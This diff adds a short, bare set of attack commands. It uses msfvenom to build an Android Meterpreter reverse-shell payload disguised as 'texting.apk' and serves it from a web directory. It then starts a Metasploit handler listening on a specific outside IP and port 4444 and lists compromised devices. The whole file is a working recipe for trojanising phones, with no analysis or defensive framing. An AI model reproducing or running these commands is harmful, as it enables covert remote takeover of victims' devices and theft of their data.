@@ -1,0 +1,14 @@
+
+msfvenom -p android/meterpreter/reverse_tcp LHOST=170.187.238.245 LPORT=4444 R> /var/www/html/texting.apk
+
+use multi/handler
+
+set PAYLOAD android/meterpreter/reverse_tcp
+
+set LHOST 170.187.238.245
+
+set LPORT 4444
+
+exploit
+
+sessions //To see the hacked device list
